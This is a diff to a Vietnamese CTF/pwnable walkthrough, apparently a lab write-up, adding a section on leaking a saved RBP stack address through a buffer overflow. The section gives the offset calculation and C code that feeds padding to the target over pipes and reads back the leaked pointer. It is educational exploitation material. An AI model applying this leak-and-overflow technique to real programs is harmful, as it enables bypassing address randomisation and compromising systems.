@@ -82,6 +82,9 @@ categories: ["Pwnable", "Reverse engineering"]
 - [Hình 4.3.1c: đọc sâu với lệnh `x/s` để phát hiện thông tin rò rỉ](#hinh-431-send2)
 - [Hình 4.3.2a: breakpoint và chạy đến API `read()` trong hàm `get_wish()`](#hinh-431-send3)
 - [Hình 4.3.2b: truyền vào 544 byte ngẫu nhiên từ pwn cyclic](#hinh-431-send4)
+- [Hình 5.3: khám phá đầu ra sau khi chương trình mục tiêu thực thi](#hinh-431-send5)
+- [Hình 5.4a: cung cấp tải trọng gây rò rỉ lần 1](#hinh-431-send6)
+- [Hình 5.4b: cung cấp tải trọng gây rò rỉ lần 2](#hinh-431-send7)
 
 ---
 
@@ -505,7 +508,63 @@ kết quả cho thấy, khi thêm gấp đôi tải trọng so với ban đầu,
 
 do đó, tôi kết luận rằng nếu cung cấp 8 byte đệm thì vùng nhớ có địa chỉ cao hơn khoảng 8 byte sẽ bị rò rỉ dữ liệu `0x7fffffffe3d0 + 8 = 0x7fffffffe3d8 (vùng rò rỉ)`, tương tự với 16 byte. Nhưng có một vấn đề, các địa chỉ của vùng nhớ trong ngăn xếp thuộc những địa chỉ không xác định nên xác suất rủi ro cao hơn, vì chúng được ngẫu nhiên hóa bởi cơ chế làm rối địa chỉ cũng như độ lệch (offset) giữa các địa chỉ trên ngăn xếp không cố định giữa các môi trường chạy khác nhau (chẳng hạn: biến môi trường, trình gỡ lỗi so với chạy thực tế, căn chỉnh ngăn xếp, ký tự kết thúc chuỗi), thậm chí có thể sai lệch byte thấp dẫn đến lỗi chương trình (SIGSEGV).
 
-Do vấn đề ấy, tôi có một giả thuyết rằng trên ngăn xếp luôn lưu sẵn các con trỏ trỏ tới chính nó - điển hình nhất là Saved RBP (con trỏ khung ngăn xếp của hàm cha được push lên ngăn xếp khi gọi hàm con). Khi lấy được địa chỉ tại Saved RBP, tôi sẽ có được một địa chỉ ngăn xếp thực tế tại thời điểm chương trình đang chạy, từ đó tính ngược ra địa chỉ của bộ đệm hoặc địa chỉ trả về thông qua khoảng cách tương đối.
+Do vấn đề ấy, tôi có một giả thuyết rằng trên ngăn xếp luôn lưu sẵn các con trỏ tới chính nó - điển hình nhất là Saved RBP (con trỏ khung ngăn xếp của hàm cha được push lên ngăn xếp khi gọi hàm con). Khi lấy được địa chỉ tại Saved RBP, tôi sẽ có được một địa chỉ ngăn xếp thực tế tại thời điểm chương trình đang chạy, từ đó tính ngược ra địa chỉ của bộ đệm hoặc địa chỉ trả về thông qua khoảng cách tương đối. (giả thuyết sẽ được khẳng định lại tại phần sau)
+
+Khi xác định hướng đi, tôi tiến hành phân tích và tính toán tải trọng hợp lệ, đủ để gây rò rỉ được địa chỉ trong Saved RBP và đối chiếu với giới hạn của bộ đệm trong hàm xem chúng có hỗ trợ không:
+
+<a id="hinh-431-send8"></a>
+
+<p align="center">
+	<kbd>
+	<img src="image/image11.png">
+	</kbd>
+</p>
+<p align="center">
+	<b>Hình 5.4c: phân tích ngăn xấp và tính toán số lượng cho tải trọng.</b>
+</p>
+
+dựa vào kết quả, tôi đã xác định địa chỉ của saved RBP là `0x7fffffffe420`, để biết được khoảng cách giữa vùng nhớ hiện tại trên ngăn xếp mà RSP đang trỏ tới (đây là địa chỉ vùng đệm sau khi `read()` được gọi) đến vùng nhớ của saved RBP, tôi chỉ cần lấy hai địa chỉ trừ cho nhau để ra kết quả. Do đó, `0x7fffffffe420 - 0x7fffffffe3d0 = 80` tương đương `0x50` nếu chuyển sang hệ cơ số 16 và giá trị này đáp ứng vừa đủ sức chứa của bộ đệm tại hàm `get_name()` (đã được dịch ngược tại [Hình 4.2b](#hinh-4-2-khamphahamgetname)).
+
+Khi đã có đủ dữ liệu cần thiết, bước tiếp theo tôi cần lập trình nên cơ chế cung cấp padding và lấy địa chỉ bị rò rỉ tại saved RBP:
+
+```c
+	int len = strlen("What's your name?\n>\nHello \n"); //tập hợp để đếm số chuỗi output của chương trình.
+	printf("Len will clean: %d\n", len);
+
+	//khởi tạo padding 'A'
+	char buf[0x50+len];
+	memset(buf, 'A', offset);
+
+	n = write(pipe_to_child[1], buf, offset);
+	if(n < 0){perror("[ERR] Failed sent padding 'A' into the target program: "); return -1;}
+	printf(GREEN "[+] Sent %d byte 'A' into the program target sucessfully\n" RESET, offset);
+
+	//đọc dọn dẹp 0x50 byte 'A'
+	int total = 0;
+	while(total < offset){
+		n = read(pipe_to_parent[0], buf + total, sizeof(buf) - total - 1); //Bài học: khi read() đã đọc ký tự trong ống, nó sẽ không còn trong đấy nữa vì đã được đọc sang bộ đệm tạm. Giống máy hút.
+		if(n <= 0) break;
+		total += n;
+	}
+
+	printf(YELLOW "[+] Information (n = %d, total = %d) of buffer after clean the pipe_to_parent: " RESET "'{", n,total);
+	for(int a = 0; a < total; a++){
+		printf("%c",buf[a]);
+	}
+	printf("'}\n");
+
+	//đọc 6byte
+	uint64_t byte_leak[8] = {0};
+	n = read(pipe_to_parent[0], byte_leak, 6);
+	if(n != 6){fprintf(stderr, "\n[ERR] Ko doc du 6 byte\n"); return -1;}
+
+	//little endian lại thành một địa chỉ hoàn chỉnh của ngăn xếp.
+	uint64_t stack_leak[8];
+	memcpy(&stack_leak, byte_leak, 6);
+	*stack_leak -= 0x220; // target = leak - 0x220
+	printf("[+] Stack leaked = 0x%lx, the text transmit: %s\n", stack_leak, stack_leak);
+
+```
 
 ### 5.5 Tính toán địa chỉ và gia công tải trọng khai thác
 ### 5.6 Gửi payload và khởi tạo bidirectional I/O relay giao tiếp với chương trình mục tiêu
